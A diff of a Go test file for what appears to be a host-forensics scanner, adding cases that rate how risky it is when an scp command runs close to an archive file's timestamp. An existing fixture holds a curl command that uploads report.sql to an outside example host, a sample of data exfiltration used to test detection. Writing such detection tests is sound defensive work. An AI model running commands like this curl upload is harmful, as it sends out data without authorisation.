@@ -40,6 +40,14 @@ func TestTrafficCorrelations(t *testing.T) {
 		{name: "unrelated untimed archive", r: model.ScanResult{
 			CmdHistory: []model.CmdHistoryItem{scp}, FileTimeline: []model.FileTimelineItem{{Path: "/tmp/another.zip"}},
 		}, category: exfilCategory, level: model.RiskMedium},
+		{name: "nearby but different named files", r: model.ScanResult{
+			FileTimeline: []model.FileTimelineItem{{Path: "/tmp/another.zip", ModTime: "2026-01-02 10:00:00"}},
+			CmdHistory:   []model.CmdHistoryItem{{Command: scp.Command, Time: "2026-01-02 10:05:00"}},
+		}, category: exfilCategory, level: model.RiskMedium},
+		{name: "nearby matching named files", r: model.ScanResult{
+			FileTimeline: []model.FileTimelineItem{{Path: "/tmp/snapshot.tar.gz", ModTime: "2026-01-02 10:00:00"}},
+			CmdHistory:   []model.CmdHistoryItem{{Command: scp.Command, Time: "2026-01-02 10:05:00"}},
+		}, category: exfilCategory, level: model.RiskHigh},
 		{name: "active uploader", r: model.ScanResult{
 			Processes:   []model.ProcessInfo{{PID: 17, Name: "curl", Cmdline: "curl --data-binary @report.sql https://archive.example.net"}},
 			Connections: []model.Connection{{PID: 17, RemoteAddr: "8.8.8.8", RemotePort: 443, Status: "ESTABLISHED"}},
